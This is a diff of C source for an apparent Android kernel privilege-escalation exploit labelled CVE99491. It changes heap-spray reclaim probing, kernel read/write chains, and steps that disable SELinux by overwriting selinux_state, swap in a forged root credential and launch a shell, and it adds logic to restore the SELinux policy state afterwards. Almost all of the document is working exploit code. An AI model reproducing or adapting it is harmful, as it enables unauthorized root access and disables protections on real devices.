-    int nold, fd_t = -1, fd_p = -1, evfd = -1, cap, matches = 0, i;
-    int free_recs = 0, armed = 0, ev_rc = -1;
-    struct evdev_close_watch iw = { .fd = -1, .wd = -1 };
-    long ev_el = 0;
-    cpu_set_t set;
-
-    for (i = 2; i < argc; i++) {
-        if (!strncmp(argv[i], "--hold=", 7))
-            o.hold = atoi(argv[i] + 7);
-        else if (!strncmp(argv[i], "--pad=", 6))
-            o.pad = atoi(argv[i] + 6);
-        else if (!strncmp(argv[i], "--wait=", 7))
-            o.wait_ms = atoi(argv[i] + 7);
-        else if (!strncmp(argv[i], "--spray=", 8))
-            o.spray_n = atoi(argv[i] + 8);
-        else if (!strncmp(argv[i], "--cpu=", 6))
-            o.cpu = atoi(argv[i] + 6);
-        else if (!strncmp(argv[i], "--allcpu=", 9))
-            o.allcpu = atoi(argv[i] + 9);
-        else if (!strncmp(argv[i], "--spread=", 9))
-            o.spread_ms = atoi(argv[i] + 9);
-        else if (!strncmp(argv[i], "--kfree=", 8))
-            o.kfree = atoi(argv[i] + 8);
-        else if (!strncmp(argv[i], "--noclose=", 10))
-            o.noclose = atoi(argv[i] + 10);
-        else if (!strncmp(argv[i], "--freedelay=", 12))
-            o.freedelay = atoi(argv[i] + 12);
-        else if (!strncmp(argv[i], "--fill=", 7))
-            o.fill = atoi(argv[i] + 7);
-        else if (!strncmp(argv[i], "--inotify=", 10))
-            o.inotify = atoi(argv[i] + 10);
-        else if (!strncmp(argv[i], "--inotify-timeout=", 18))
-            o.inotify_timeout = atoi(argv[i] + 18);
-        else {
-            fprintf(stderr, "usage: %s reclaim-probe [--hold=0|1] "
-                    "[--pad=0|1] [--wait=MS] [--spray=N] [--cpu=N] "
-                    "[--allcpu=0|1] [--spread=MS] [--kfree=0|1] "
-                    "[--noclose=0|1] [--freedelay=MS] [--fill=N] "
-                    "[--inotify=0|1] [--inotify-timeout=MS]\n",
-                    argv[0]);
-            return 2;
-        }
-    }
-    CPU_ZERO(&set);
-    CPU_SET(o.cpu, &set);
-    if (sched_setaffinity(0, sizeof(set), &set) != 0) {
-        perror("sched_setaffinity");
-        return 1;
-    }
-    g_prof.spray_len = 1664;
-    g_prof.spray_pairs = 24;
-    if (spray_setup() < 0)
-        return 1;
-    nold = list_events(old);
-    if (oracle_capture_begin() != 0) {
-        printf("[reclaim] result=fail tracefs\n");
-        return 1;
-    }
-    fd_t = uhid_open();
-    if (fd_t < 0 ||
-        uhid_create(fd_t, NAME_TOUCH, PHYS_COMMON, 0x1101, rdesc_touch,
-                    sizeof(rdesc_touch)) < 0) {
-        printf("[reclaim] result=fail uhid\n");
-        if (fd_t >= 0)
-            close(fd_t);
-        oracle_end();
-        return 1;
-    }
-    pump_until_start(fd_t, now_ms() + 2000);
-    usleep(50000);
-    cap = oracle_capture_touch(&touch);
-    oracle_end();
-    printf("[reclaim] capture=%d touch=%#llx\n", cap, touch);
-    if (cap != 0) {
-        uhid_destroy(fd_t);
-        close(fd_t);
-        return 1;
-    }
-    if (o.hold) {
-        if (probe_second_new_event(old, nold, node, sizeof(node),
-                                   name, sizeof(name)) < 0) {
-            printf("[reclaim] result=fail no second evdev\n");
-            uhid_destroy(fd_t);
-            close(fd_t);
-            return 1;
-        }
-        evfd = open(node, O_RDONLY | O_NONBLOCK | O_CLOEXEC);
-        printf("[reclaim] hold=%d node=%s name=%s fd=%d\n", o.hold, node,
-               name, evfd);
-        if (evfd >= 0 && o.inotify) {
-            if (evdev_watch_open(&iw, node) == 0)
-                printf("[reclaim] inotify watch %s\n", node);
-            else
-                printf("[reclaim] inotify watch failed: %s\n",
-                       strerror(errno));
-        }
-        if (evfd < 0) {
-            uhid_destroy(fd_t);
-            close(fd_t);
-            return 1;
-        }
-    }
-    if (o.pad) {
-        fd_p = uhid_open();
-        if (fd_p < 0 ||
-            uhid_create(fd_p, NAME_PAD, PHYS_COMMON, 0x1102, rdesc_pad,
-                        sizeof(rdesc_pad)) < 0) {
-            printf("[reclaim] result=fail pad\n");
-            if (fd_p >= 0)
-                close(fd_p);
-            uhid_destroy(fd_t);
-            close(fd_t);
-            return 1;
-        }
-        pump_until_start(fd_p, now_ms() + 2000);
-        usleep(50000);
-    }
-    if (o.kfree && (!o.hold || o.noclose)) {
-        if (oracle_spray_begin() != 0) {
-            printf("[reclaim] result=fail tracefs-kfree\n");
-            uhid_destroy(fd_t);
-            close(fd_t);
-            return 1;
-        }
-        armed = 1;
-    }
-    uhid_destroy(fd_t);
-    close(fd_t);
-    if (iw.fd >= 0) {
-        ev_rc = evdev_watch_wait(&iw, o.inotify_timeout, &ev_el);
-        printf("[reclaim] inotify ev=%d elapsed=%ld\n", ev_rc, ev_el);
-    }
-    usleep((useconds_t)o.wait_ms * 1000);
-    if (o.fill > 0 && o.hold) {
-        unsigned char *fb = malloc(g_prof.spray_len);
-
-        if (fb) {
-            memset(fb, 0x42, g_prof.spray_len);
-            (void)spray_local(o.fill, fb);
-            free(fb);
-        }
-    }
-    if (evfd >= 0 && !o.noclose) {
-        /* Arm just before the close: the wait can run for seconds and
-         * would otherwise flood the per-CPU ring before the free. */
-        if (o.kfree && !armed) {
-            if (oracle_spray_begin() != 0) {
-                printf("[reclaim] result=fail tracefs-kfree\n");
-                return 1;
-            }
-            armed = 1;
-        }
-        close(evfd);
-        evfd = -1;
-    }
-    if (o.kfree) {
-        /* Let a close-triggered free land in the ring, then scan every
-         * CPU so the record's CPU identifies who dropped the last ref. */
-        usleep((useconds_t)o.freedelay * 1000);
-        trace_wr(TR_PATH "/tracing_on", "0");
-        rb = malloc(4 << 20);
-        if (rb) {
-            for (int c = 0; c < 8; c++) {
-                long got = trace_read_cpu(c, rb, 4 << 20);
-
-                if (got > 0)
-                    free_recs += probe_scan_free(rb, (size_t)got, touch, c);
-            }
-            free(rb);
-            rb = NULL;
-        }
-        printf("[reclaim] free_records=%d\n", free_recs);
-        trace_wr(TR_PATH "/tracing_on", "1");
-    } else if (oracle_spray_begin() != 0) {
-        printf("[reclaim] result=fail tracefs-spray\n");
-        oracle_end();
-        return 1;
-    }
-    spray_buf = malloc(g_prof.spray_len);
-    if (!spray_buf) {
-        oracle_end();
-        return 1;
-    }
-    memset(spray_buf, 0x41, g_prof.spray_len);
-    if (o.spray_n > 0) {
-        int sr;
-
-        if (o.spread_ms > 0)
-            sr = spray_spread(o.spray_n, o.spread_ms, spray_buf);
-        else if (o.allcpu)
-            sr = spray_fire(o.spray_n, spray_buf);
-        else
-            sr = spray_local(o.spray_n, spray_buf);
-        if (sr < 0) {
-            printf("[reclaim] result=fail spray\n");
-            oracle_end();
-            free(spray_buf);
-            return 1;
-        }
-    }
-    usleep(20000);
-    trace_wr(TR_PATH "/tracing_on", "0");
-    rb = malloc(4 << 20);
-    if (rb) {
-        for (int c = 0; c < 8; c++) {
-            long got = trace_read_cpu(c, rb, 4 << 20);
-
-            if (got > 0)
-                matches += probe_scan_ptr(rb, (size_t)got, touch, c);
-        }
-        free(rb);
-    }
-    oracle_end();
-    evdev_watch_close(&iw);
-    free(spray_buf);
-    if (fd_p >= 0)
-        close(fd_p);
-    printf("[reclaim] result=%s hold=%d pad=%d wait=%d spray=%d "
-           "free=%d ev=%d matches=%d\n",
-           matches ? "hit" : "miss", o.hold, o.pad, o.wait_ms, o.spray_n,
-           free_recs, ev_rc, matches);
-    return 0;
-}
-
 /* --- tracefs wait-mode child and escalation helpers ------------------ */
 
 static int read_line_timeout(int fd, char *buf, size_t cap, long timeout_ms) {
@@ -5231,7 +4504,61 @@ static int selinux_off_uchain(struct anchor *a, unsigned long long base,
                               unsigned long long slide, int *tries) {
     unsigned long long target = slide + SYM_SELINUX_STATE + SEL_ENF_OFF - 7;
     struct pchain cp = { .a = a, .base = base, .slide = slide, .started = 1 };
+    unsigned char buf[16], prev[16];
     int ok = 0;
+
+    /* Save the 12-byte head before the eight zero bytes land: this write
+     * clears enforcing AND initialized AND policycap[0..1], and the caller can
+     * only put enforcing back through selinuxfs.  Without the saved words a
+     * successful tracefs run left the device with initialized=0 until a
+     * reboot (unknown-SID flood, system_server dying, vendor audio EACCES).
+     * Same defect class as the no-tracefs path. */
+    {
+        unsigned w[3], got = 0;
+        int k;
+
+        memset(prev, 0, sizeof(prev));
+        g_read_allow_same = 1;
+        for (k = 0; k < 3; k++) {
+            memset(buf, 0, sizeof(buf));
+            if (read_static(&cp, slide + SYM_SELINUX_STATE + SEL_ENF_OFF + 4 * k,
+                            prev, buf, 4, g_prof.spray_count) == 0) {
+                memcpy(&w[k], buf, 4);
+                got++;
+            } else
+                w[k] = 0xdeadbeefu;
+            memcpy(prev, buf, 4);
+        }
+        g_read_allow_same = 0;
+        g_sel_orig  = w[0];
+        g_sel_orig2 = w[1];
+        g_sel_orig3 = w[2];
+        printf("[sel] raw = %#x %#x %#x (got %u/3)\n", w[0], w[1], w[2], got);
+        PLOG("sel raw %#x %#x %#x got=%u\n", w[0], w[1], w[2], got);
+        {
+            int sane = 1, j;
+            unsigned char *pb = (unsigned char *)w;
+
+            for (j = 0; j < 12; j++)
+                if (pb[j] > 1)
+                    sane = 0;
+            if (w[0] == 0xdeadbeefu || w[1] == 0xdeadbeefu ||
+                w[2] == 0xdeadbeefu)
+                sane = 0;
+            if (!sane) {
+                g_sel_orig_ok = 0;
+                g_sel_word_mask = 1;
+                g_sel_orig  = 0x01010101u;
+                g_sel_orig2 = 0;
+                g_sel_orig3 = 0;
+                printf("[sel] raw implausible -> word0 only\n");
+                PLOG("sel raw implausible, mask=1\n");
+            } else {
+                g_sel_orig_ok = 1;
+                g_sel_word_mask = 7;
+            }
+        }
+    }
 
     *tries = 0;
     for (int t = 0; t < 6 && !ok; t++) {
@@ -5246,6 +4573,16 @@ static int selinux_off_uchain(struct anchor *a, unsigned long long base,
         if (enforce == 0)
             ok = 1;
         printf("[*] selinux fire try %d: enforce=%d\n", *tries, enforce);
+    }
+    if (ok) {
+        /* Arm the abort path so a later failure still restores the head. */
+        static struct pchain s_cp;
+
+        s_cp = cp;
+        g_abort_pa = &s_cp;
+        g_abort_sel = slide + SYM_SELINUX_STATE + SEL_ENF_OFF;
+        g_abort_spray_n = (long)g_prof.spray_count;
+        g_abort_armed = 1;
     }
     return ok ? 0 : -1;
 }
@@ -5364,20 +4701,6 @@ static int run_real_cred(struct anchor *a, unsigned long long base,
             }
             ok = *(unsigned long long *)buf == p0;
         }
-        if (getenv("CVE99491_DIAG_WRITE")) {
-            unsigned dv = 0;
-            int wrc = pchain_re(&pa, base + UHID_WAITQ_SELF, EV_PWR,
-                                0xbeef, 0, spray_n);
-
-            PLOG("diag write rc=%d\n", wrc);
-            usleep(80000);
-            if (wrc == 0 && leak_read(a->fd, a->evfd, NULL, 1, &dv) == 0) {
-                printf("[diag] leak@waitq_self=%#x (expect 0xbeef0016)\n", dv);
-                PLOG("diag leak=%#x\n", dv);
-            } else {
-                PLOG("diag leak failed\n");
-            }
-        }
         if (!ok) {
             PLOG("self cell mismatch got=%#llx want=%#llx (continuing)\n",
                  *(unsigned long long *)buf, p0);
@@ -5400,61 +4723,51 @@ static int run_real_cred(struct anchor *a, unsigned long long base,
          * n+1-byte copy aborts in hardened usercopy (kernel BUG).  Measured
          * on 6.6: the base-scan variant rebooted the device.  Keep it behind
          * an explicit switch while the host-selection strategy is redesigned. */
-        if (getenv("CVE99491_RD_HUNT"))
-            rd_host_hunt(&pa, base, spray_n);
 
         /* 2. Arm the uinput trigger now.  The input_dev_list walk needs
          * only the KASLR slide and our pre-created uinput device, not the
          * task, so every later read/write can run without a reclaim. */
-        if (getenv("CVE99491_NO_UINPUT")) {
-            /* Test-only: force the pad chain so the guarded short-read path
-             * gets exercised on kernels where uinput normally works. */
-            printf("[!] CVE99491_NO_UINPUT: pad chain forced (test)\n");
-            PLOG("no-uinput forced (test)\n");
-        } else {
-            /* uinput creation is occasionally transient: UI_DEV_CREATE or the
-             * chain handshake fails once and succeeds on the next attempt
-             * (field: "uinput setup failed" runs that pass when retried).  The
-             * old code degraded straight to the pad chain, whose writes land
-             * far less reliably -- that is where the rare "initialized byte
-             * restore failed" aborts and the window panics came from.
-             * CVE99491_UINPUT_RETRY=1 enables the rebuild-and-retry loop so the
-             * two behaviours can be A/B'd with everything else held fixed. */
-            /* Default ON: a transient uinput failure used to drop us onto the
-             * pad chain, whose writes land only ~27% of the time (high-N
-             * probe) -- that is slow AND dangerous.  CVE99491_UINPUT_RETRY=0
-             * restores the single-shot behaviour for A/B. */
-            int tries = getenv("CVE99491_UINPUT_RETRY") &&
-                                !strcmp(getenv("CVE99491_UINPUT_RETRY"), "0")
-                            ? 1
-                            : 5;
-            int armed = 0;
+        /* uinput creation is occasionally transient: UI_DEV_CREATE or the
+         * chain handshake fails once and succeeds on the next attempt
+         * (field: "uinput setup failed" runs that pass when retried).  The
+         * old code degraded straight to the pad chain, whose writes land
+         * far less reliably -- that is where the rare "initialized byte
+         * restore failed" aborts and the window panics came from.
+         * CVE99491_UINPUT_RETRY=0 restores the single-shot behaviour so the
+         * two can be A/B'd with everything else held fixed. */
+         /* Default ON (5 tries): a transient uinput failure used to drop us
+         * onto the pad chain, whose writes land only ~27% of the time (high-N
+         * probe) -- that is slow AND dangerous. */
+        int tries = getenv("CVE99491_UINPUT_RETRY") &&
+                            !strcmp(getenv("CVE99491_UINPUT_RETRY"), "0")
+                        ? 1
+                        : 5;
+        int armed = 0;
 
-            for (i = 0; i < tries && !armed; i++) {
+        for (i = 0; i < tries && !armed; i++) {
+            if (g_uin_fd < 0) {
+                g_uin_fd = uinput_trigger_open();
                 if (g_uin_fd < 0) {
-                    g_uin_fd = uinput_trigger_open();
-                    if (g_uin_fd < 0) {
-                        usleep(20000);
-                        continue;
-                    }
+                    usleep(20000);
+                    continue;
                 }
-                if (uchain_setup(&pa, slide, spray_n) == 0) {
-                    armed = 1;
-                    break;
-                }
-                close(g_uin_fd);
-                g_uin_fd = -1;
-                usleep(30000);
             }
-            if (armed) {
-                g_uchain = 1;
-                if (i)
-                    PLOG("uinput armed after %d retr%s\n", i + 1,
-                         i == 1 ? "y" : "ies");
-            } else {
-                printf("[!] uinput trigger unavailable; pad chain fallback\n");
-                PLOG("uinput setup failed; pad chain fallback\n");
+            if (uchain_setup(&pa, slide, spray_n) == 0) {
+                armed = 1;
+                break;
             }
+            close(g_uin_fd);
+            g_uin_fd = -1;
+            usleep(30000);
+        }
+        if (armed) {
+            g_uchain = 1;
+            if (i)
+                PLOG("uinput armed after %d retr%s\n", i + 1,
+                     i == 1 ? "y" : "ies");
+        } else {
+            printf("[!] uinput trigger unavailable; pad chain fallback\n");
+            PLOG("uinput setup failed; pad chain fallback\n");
         }
 
         /* 3. __per_cpu_offset[]: per-cpu arenas are not slab objects.
@@ -5563,10 +4876,6 @@ static int run_real_cred(struct anchor *a, unsigned long long base,
         }
         printf("[+] task pointer verified through comm\n");
         PLOG("task verified\n");
-        if (getenv("CVE99491_REHEARSE")) {
-            rehearse_chain(&pa, slide, atoi(getenv("CVE99491_REHEARSE")));
-            _exit(0);
-        }
 
         /* 7. SELinux permissive.  Eight zero bytes at selinux_state also
          * clear initialized: with the policy "not initialized"
@@ -5708,8 +5017,10 @@ static int run_real_cred(struct anchor *a, unsigned long long base,
                         uchain_abs_defuzz(&pa, sel + 4, 0,
                                           (int)0x01000001u) == 0)
                         wrote = 1;
-                } else if (pchain_re(&pa, sel, EV_SYN, SYN_REPORT, 0,
-                                     spray_n) == 0) {
+                } else if (pchain_abs_defuzz(&pa, sel, 0,
+                                              (int)0x01010000u, spray_n) == 0 &&
+                           pchain_abs_defuzz(&pa, sel + 4, 0,
+                                             (int)0x01000001u, spray_n) == 0) {
                     spray_drain();
                     wrote = 1;
                 }
@@ -5733,29 +5044,6 @@ static int run_real_cred(struct anchor *a, unsigned long long base,
             abort_armed_and_park("selinux_state write did not land");
         printf("[+] SELinux permissive (policy live)\n");
         PLOG("selinux off\n");
-        if (getenv("CVE99491_STOP_AFTER_PERMISSIVE")) {
-            int dok3 = 0;
-
-            for (i = 0; i < 3 && !dok3; i++) {
-                if (g_uchain) {
-                    if (uchain_re(&pa, base + UHID_OUTQ_OFF, EV_ABS, 0, 0) < 0)
-                        continue;
-                    if (uchain_re(&pa, base + UHID_OUTQ_OFF + 4, EV_ABS, 0,
-                                  0) < 0)
-                        continue;
-                    dok3 = 1;
-                } else if (pchain_re(&pa, base + UHID_OUTQ_OFF, EV_SYN,
-                                     SYN_REPORT, 0, spray_n) == 0) {
-                    spray_drain();
-                    dok3 = 1;
-                }
-            }
-            printf("[stop] permissive-only: disarm=%d, no cred swap\n", dok3);
-            fflush(stdout);
-            PLOG("stop permissive-only disarm=%d\n", dok3);
-            oracle_shutdown();
-            _exit(0);
-        }
         /* Protect the holder (and this shell) from the only unsolicited
          * holder death besides shutdown: lmkd/OOM.  Written while
          * permissive, inherited across the coming fork(). */
@@ -5922,123 +5210,6 @@ static int run_real_cred(struct anchor *a, unsigned long long base,
                 abort_armed_and_park("real_cred did not take the forged cred");
             printf("[+] cred == real_cred (cap_effective=%#llx)\n", eff);
         }
-        if (getenv("CVE99491_STOP_AFTER_SWAP")) {
-            printf("[stop] swap-only: uid=%u euid=%u, no further chain ops\n",
-                   (unsigned)getuid(), (unsigned)geteuid());
-            fflush(stdout);
-            PLOG("stop swap-only uid=%u euid=%u\n", (unsigned)getuid(),
-                 (unsigned)geteuid());
-            oracle_shutdown();
-            for (;;)
-                pause();
-        }
-
-        if (getenv("CVE99491_HOLD_ROOT")) {
-            /* Proof-of-root variant: stay alive with the swapped cred so the
-             * elevation can be verified from another process. */
-            char st[256];
-            int sfd, sn;
-
-            {   /* disarm outq[0] first: it still points at kernel memory */
-                int dok2 = 0;
-
-                for (i = 0; i < 3 && !dok2; i++) {
-                    if (g_uchain) {
-                        if (uchain_re(&pa, base + UHID_OUTQ_OFF, EV_ABS, 0, 0) < 0)
-                            continue;
-                        if (uchain_re(&pa, base + UHID_OUTQ_OFF + 4, EV_ABS,
-                                      0, 0) < 0)
-                            continue;
-                        dok2 = 1;
-                    } else if (pchain_re(&pa, base + UHID_OUTQ_OFF, EV_SYN,
-                                         SYN_REPORT, 0, spray_n) == 0) {
-                        spray_drain();
-                        dok2 = 1;
-                    }
-                }
-                PLOG("hold disarm=%d\n", dok2);
-            }
-            printf("[hold] uid=%u euid=%u gid=%u\n", (unsigned)getuid(),
-                   (unsigned)geteuid(), (unsigned)getgid());
-            PLOG("hold uid=%u euid=%u\n", (unsigned)getuid(),
-                 (unsigned)geteuid());
-            fflush(stdout);
-            sfd = open("/proc/self/status", O_RDONLY | O_CLOEXEC);
-            if (sfd >= 0) {
-                sn = (int)read(sfd, st, sizeof(st) - 1);
-                if (sn > 0) {
-                    st[sn] = 0;
-                    printf("[hold] status:\n%s\n", st);
-                    fflush(stdout);
-                }
-                close(sfd);
-            }
-            oracle_shutdown();
-            printf("[hold] oracle down, parking\n");
-            fflush(stdout);
-            for (;;)
-                pause();
-        }
-
-        if (getenv("CVE99491_SKIP_SETCON")) {
-            /* Endgame variant: keep the kernel-SID cred (permissive left
-             * on) and exec the shell directly.  setcon() is skipped. */
-            int dok = 0;
-
-            /* The permissive recipe zeroed the whole word, which clears the
-             * bitfield "initialized" bit (bit1 on this kernel).  Put it back
-             * before disarming: KernelSU's late-load must be able to read the
-             * live policy, and a system left "not initialized" dies later.
-             * Enforcing is (re)fixed through selinuxfs by the handover. */
-            /* Put the policy head back before disarming.  The old code wrote a
-             * hard-coded word 2 (initialized at +1, i.e. 6.6 only); on 6.1
-             * initialized sits at +2 and byte +1 is checkreqprot, so that word
-             * left the policy looking "not loaded".  The helper below writes the
-             * saved head with enforcing=0 / initialized=1 by offset. */
-            sel_restore_head_best_effort();
-
-            /* Put the policy head back BEFORE disarming: this branch used to
-             * exec with initialized still 0, so the system degraded into
-             * unknown-SID flooding and a black screen even though the run
-             * "succeeded" (field: PJX110 / 6.1.118).  The restore needs a
-             * live anchor, so it must run before outq arm is cleared. */
-            sel_restore_head_best_effort();
-
-            for (i = 0; i < 3 && !dok; i++) {
-                if (g_uchain) {
-                    if (uchain_re(&pa, base + UHID_OUTQ_OFF, EV_ABS, 0, 0) < 0)
-                        continue;
-                    if (uchain_re(&pa, base + UHID_OUTQ_OFF + 4, EV_ABS, 0,
-                                  0) < 0)
-                        continue;
-                    dok = 1;
-                } else if (pchain_re(&pa, base + UHID_OUTQ_OFF, EV_SYN,
-                                     SYN_REPORT, 0, spray_n) == 0) {
-                    spray_drain();
-                    dok = 1;
-                }
-            }
-            printf("[+] skip-setcon: outq disarm=%d, exec sh permissive\n",
-                   dok);
-            PLOG("skip-setcon disarm=%d\n", dok);
-
-            oracle_shutdown();
-            {
-                /* Honour CVE99491_SHELL_CMD here too: this branch used to
-                 * exec a hard-coded diagnostic, so a late-load command was
-                 * silently ignored (that is why the handover script never
-                 * ran during the kernel-domain runs). */
-                const char *scmd = getenv("CVE99491_SHELL_CMD");
-
-                if (scmd && *scmd)
-                    execl("/system/bin/sh", "sh", "-c", scmd,
-                          (char *)NULL);
-            }
-            execl("/system/bin/sh", "sh", "-c",
-                  "{ id; echo ---; getenforce; echo ---; "
-                  "cat /proc/self/attr/current; } 2>&1", (char *)NULL);
-            _exit(3);
-        }
 
         /* 11. setcon while still permissive.  The kernel takes the
          * LSM_ATTR_CURRENT path of selinux_lsm_setattr: prepare_creds()
@@ -6160,7 +5331,9 @@ static int run_real_cred(struct anchor *a, unsigned long long base,
              * services (activity/package) within seconds and the manager dies
              * with a JNI fatal error.  With initialized left at 0 the patch
              * fails harmlessly ("sepol: cmd #N failed") and everything works.
-             * Kept behind CVE99491_SEL_INITBIT for experiments only. */
+             * Restoring is the DEFAULT: CVE99491_NO_SEL_RESTORE=1 skips it.
+             * (The old comment here named a CVE99491_SEL_INITBIT switch that
+             * never existed and claimed this was "DEFAULT OFF" -- both wrong.) */
             if (!getenv("CVE99491_NO_SEL_RESTORE")) {
                 /* Put the whole 12-byte head back, minus the enforcing bit.
                  * This restores policycap[] (EXTSOCKCLASS and friends) and the
@@ -6330,6 +5503,7 @@ static int run_real_cred(struct anchor *a, unsigned long long base,
                     abort_armed_and_park("outq disarm failed");
                 printf("[+] outq disarmed\n");
                 PLOG("outq disarmed\n");
+                disarm_mark();
             }
 
             /* 11-2. back to enforcing through selinuxfs.  sel_write_enforce
@@ -6507,7 +5681,10 @@ static int run_tracefs(struct anchor *a, unsigned long long base,
         snprintf(sbuf, sizeof sbuf, "%#llx", slide);
         setenv("CVE99491_SLIDE", sbuf, 1);
         setenv("CVE99491_SYMS", o->syms_path, 1);
-        setenv("CVE99491_WORK", g_prof.ksu_workdir, 1);
+        /* The ksu-load child reads CVE99491_WORKDIR (see the getenv in main);
+         * the old name had no reader at all, so a custom --workdir never
+         * reached the child. */
+        setenv("CVE99491_WORKDIR", g_prof.ksu_workdir, 1);
     }
     child = spawn_wait_child(o->cpu, &go, &st);
     if (child < 0) {
@@ -6786,9 +5963,20 @@ static int run_tracefs(struct anchor *a, unsigned long long base,
             waitpid(child, &status, 0);
             printf("[+] child shell exited status=%#x\n", status);
         }
+        /* Put the policy head back before the enforcing flip: selinux_off_uchain
+         * zeroed enforcing AND initialized AND policycap[0..1], and selinuxfs
+         * can only restore the enforcing bit.  Without this the device runs
+         * with initialized=0 until a reboot. */
+        if (g_abort_armed)
+            (void)sel_restore_head_via_abort_chain();
         /* Best effort: leave the device enforcing again.  late-load.sh may
-         * already have done it through selinuxfs. */
-        (void)restore_enforcing_try();
+         * already have done it through selinuxfs.  Skip it when the head is
+         * still uninitialized -- enforcing=1 on top of initialized=0 is the
+         * combination that bricks a running system. */
+        if (!g_abort_armed)
+            (void)restore_enforcing_try();
+        else
+            printf("[!] enforcing left at 0 (initialized still 0)\n");
         {
             pid_t h = fork();
             if (h == 0)
@@ -6937,8 +6125,74 @@ static int run_no_tracefs_fakecred(struct anchor *a, unsigned long long base,
     PLOG("task=%#llx idle=%#llx\n", task, idle);
 
     /* 6. SELinux off: eight zero bytes clear enforcing/initialized.  If
-     * selinuxfs is unreadable, verify the state bytes directly. */
+     * selinuxfs is unreadable, verify the state bytes directly.
+     *
+     * Save the head first.  This mode used to leave the device with
+     * enforcing=0 + initialized=0 + policycap[] all zero forever: the
+     * non-ksu branch below forks a shell and parks, never restoring
+     * anything (the old comment claimed the restore lived in the ksu
+     * branch, which App never enters -- it does not pass --ksu).  A
+     * running system whose policy looks "not initialized" floods
+     * unknown-SID messages, system_server dies minutes later, and the
+     * zeroed policycap[] takes vendor audio down on the next userspace
+     * restart.  So: read the three words now, restore them at the end. */
     sel = SYM_SELINUX_STATE + slide + SEL_ENF_OFF;
+    {
+        unsigned w[3], got = 0;
+        int k;
+
+        g_read_allow_same = 1;
+        for (k = 0; k < 3; k++) {
+            memset(buf, 0, 16);
+            if (read_static(&pa, sel + 4 * k, prev, buf, 4, o->spray_n) == 0) {
+                memcpy(&w[k], buf, 4);
+                got++;
+            } else
+                w[k] = 0xdeadbeefu;
+            /* Keep the stale-window baseline on the selinux words: without
+             * this the next read_static() below compares against whatever
+             * prev held before (the rq->curr bytes), so its stale check
+             * accepts every value and cannot reject a repeat window. */
+            memcpy(prev, buf, 4);
+        }
+        g_read_allow_same = 0;
+        g_sel_orig  = w[0];
+        g_sel_orig2 = w[1];
+        g_sel_orig3 = w[2];
+        printf("[sel] raw = %#x %#x %#x (got %u/3)\n", w[0], w[1], w[2], got);
+        PLOG("sel raw %#x %#x %#x got=%u\n", w[0], w[1], w[2], got);
+        /* Same sanity rule as run_real_cred: every byte of a real head is a
+         * bool.  An implausible read means we may only write word 0 back --
+         * guessing policycap[] is worse than leaving it alone. */
+        {
+            int sane = 1, j;
+            unsigned char *pb = (unsigned char *)w;
+
+            for (j = 0; j < 12; j++)
+                if (pb[j] > 1)
+                    sane = 0;
+            if (w[0] == 0xdeadbeefu || w[1] == 0xdeadbeefu ||
+                w[2] == 0xdeadbeefu)
+                sane = 0;
+            if (!sane) {
+                g_sel_orig_ok = 0;
+                g_sel_word_mask = 1;
+                g_sel_orig  = 0x01010101u;
+                g_sel_orig2 = 0;
+                g_sel_orig3 = 0;
+                printf("[sel] raw implausible -> word0 only, policycap left untouched\n");
+                PLOG("sel raw implausible, mask=1 (word0 only)\n");
+            } else {
+                g_sel_orig_ok = 1;
+                g_sel_word_mask = 7;
+            }
+        }
+        /* Arm the abort path: it restores through the same saved words. */
+        g_abort_pa = &pa;
+        g_abort_sel = sel;
+        g_abort_spray_n = o->spray_n;
+        g_abort_armed = 1;
+    }
     ok = 0;
     for (i = 0; i < 4 && !ok; i++) {
         int ef;
@@ -7137,6 +6391,91 @@ static int run_no_tracefs_fakecred(struct anchor *a, unsigned long long base,
         abort_armed_and_park("ksu loader failed");
     }
 
+    /* 12. Put the policy head back.  Without this the non-ksu branch left
+     * enforcing=0 + initialized=0 + policycap[] zeroed for the rest of the
+     * boot (see the save site above).  Words 1 and 2 are only written when
+     * the head was really read back -- g_sel_word_mask gates that.
+     *
+     * Word 0 goes through sel_restore_word(): it clears ONLY the enforcing
+     * byte and sets ONLY the initialized byte on the saved value.  Writing the
+     * saved word verbatim (with enforcing=1) would close the permissive window
+     * before the handover shell runs, and late-load.sh then cannot rmmod the
+     * vendor guard or call ksud -- exactly the failure this mode already had.
+     * real_cred does the same at its step 11. */
+    {
+        unsigned w[3];
+        int k, wrote = 0;
+
+        for (k = 0; k < 3; k++) {
+            int r;
+
+            if (!(g_sel_word_mask & (1u << k)))
+                continue;
+            w[k] = (k == 0) ? sel_restore_word()
+                            : (k == 1) ? g_sel_orig2 : g_sel_orig3;
+            r = uchain_abs_defuzz(&pa, sel + 4 * k, 0, (int)w[k]);
+            if (r < 0)
+                break;
+            wrote++;
+        }
+        /* Only a head that actually went back may disarm the abort path.  A
+         * constant "restored = 1" here let a failed first write disarm the
+         * guard, so the disarm failure below flipped enforcing back on top of
+         * initialized=0 -- the one combination that bricks a running system. */
+        if (wrote > 0) {
+            printf("[*] selinux head restored (%d word%s, mask=%d)\n",
+                   wrote, wrote == 1 ? "" : "s", g_sel_word_mask);
+            PLOG("selinux head restored wrote=%d mask=%d\n", wrote,
+                 g_sel_word_mask);
+            g_abort_armed = 0;
+        } else {
+            printf("[!] selinux head restore FAILED; abort path stays armed\n");
+            PLOG("selinux head restore failed, still armed\n");
+        }
+
+        /* 12-1. Disarm outq[0..1]: uhid_char_release() kfree()s every non-NULL
+         * slot and it still points at the last read target. */
+        {
+            int disarmed = 0;
+
+            for (i = 0; i < 3 && !disarmed; i++) {
+                if (nt_write(&pa, base + UHID_OUTQ_OFF, EV_ABS, 0, 0) == 0 &&
+                    nt_write(&pa, base + UHID_OUTQ_OFF + 4, EV_ABS, 0, 0) == 0)
+                    disarmed = 1;
+            }
+            if (!disarmed)
+                abort_armed_and_park("outq disarm failed");
+            printf("[+] outq disarmed\n");
+            PLOG("outq disarmed\n");
+            disarm_mark();
+        }
+
+        /* 12-2. Enforcing stays 0 for the handover: sel_restore_word() above
+         * cleared it on purpose, and the shell below needs the permissive
+         * window to rmmod the vendor guard and run ksud.  The App passes
+         * CVE99491_KEEP_PERMISSIVE=1 for exactly this reason; only an explicit
+         * opt-out (no env) restores enforcing, and it does so AFTER the shell
+         * has been handed over -- flipping it here would make late-load.sh
+         * fail with EACCES on selinuxfs. */
+        if (!getenv("CVE99491_KEEP_PERMISSIVE")) {
+            int fd = open("/sys/fs/selinux/enforce", O_WRONLY | O_CLOEXEC);
+
+            if (fd >= 0) {
+                (void)!write(fd, "1", 1);
+                close(fd);
+            }
+            printf("[*] getenforce now %d\n", selinux_enforce_now());
+            PLOG("enforce=%d\n", selinux_enforce_now());
+        } else {
